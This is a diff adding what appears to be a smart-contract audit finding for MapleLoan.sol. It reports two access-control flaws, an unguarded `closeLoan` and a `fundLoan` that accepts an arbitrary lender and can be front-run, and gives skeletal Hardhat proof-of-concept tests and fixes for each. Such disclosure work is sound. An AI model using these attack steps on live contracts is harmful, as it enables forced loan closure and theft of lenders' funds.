@@ -1,0 +1,55 @@
+Based on the analysis of the `MapleLoan.sol` contract, there are two significant access control issues that can lead to severe consequences such as force-closing a loan or stealing funds via front-running.
+
+### 1. `closeLoan` (Line 585-591)
+**Reason:** The `closeLoan` function lacks any access control, allowing any external address to call it. If there are enough `drawableFunds` in the contract (or if the attacker provides the necessary amount), an attacker can force-close the loan early. This deprives the borrower of the loan they intended to keep open, forces them to pay early fees, and moves the funds to `claimableFunds` for the lender. It should be protected by an `onlyBorrower` modifier (or equivalent check), matching the pattern already used by `drawdownFunds` and `removeCollateral`.
+
+**Proof of Concept:**
+```javascript
+const { expect } = require("chai");
+const { ethers } = require("hardhat");
+
+describe("MapleLoan Access Control", function () {
+    it("Anyone can force-close the loan via closeLoan", async function () {
+        // Setup: Deploy loan, fund it, and drawdown. 
+        // Assume the borrower has enough drawableFunds to cover the early payment.
+        
+        // Attacker force-closes the loan
+        await loan.connect(attacker).closeLoan(0);
+        
+        // The loan is now closed, borrower loses the loan
+        expect(await loan.principal()).to.equal(0);
+        expect(await loan.paymentsRemaining()).to.equal(0);
+    });
+});
+```
+
+### 2. `fundLoan` (Line 625-640)
+**Reason:** The `fundLoan` function allows any external address to specify an arbitrary `lender_` address and become the lender. This creates a critical front-running vulnerability. An attacker can observe a legitimate lender's `fundLoan` transaction in the mempool and front-run it by calling `fundLoan(attackerAddress, attackerAmount)`. The attacker becomes the `_lender`, and when the legitimate lender's transaction executes, their funds are redirected to the attacker via the `FundsRedirected` logic. Furthermore, if a legitimate lender sends funds to the contract directly (e.g., via `transfer`) before calling `fundLoan`, an attacker can call `fundLoan(attackerAddress, 0)` to claim the lender role and steal those unaccounted funds. The function should either restrict who can call it, use `msg.sender` as the lender instead of a parameter, or implement a `pendingLender` mechanism for the initial funding.
+
+**Proof of Concept:**
+```javascript
+const { expect } = require("chai");
+const { ethers } = require("hardhat");
+
+describe("MapleLoan Access Control", function () {
+    it("Anyone can become the lender and steal funds via fundLoan", async function () {
+        // Setup: Deploy loan contract, assume principalRequested is 1000.
+        
+        // Legitimate lender approves the loan contract to spend funds
+        await fundsAsset.connect(lender).approve(loan.address, 1000);
+        
+        // Attacker front-runs the lender's fundLoan transaction
+        await fundsAsset.connect(attacker).approve(loan.address, 1000);
+        await loan.connect(attacker).fundLoan(attacker.address, 1000);
+        
+        // The attacker is now the lender
+        expect(await loan.lender()).to.equal(attacker.address);
+        
+        // The legitimate lender's transaction executes, but their funds are redirected to the attacker
+        await loan.connect(lender).fundLoan(lender.address, 1000);
+        
+        // The attacker has stolen the lender's funds
+        expect(await fundsAsset.balanceOf(attacker.address)).to.be.gt(0);
+    });
+});
+```
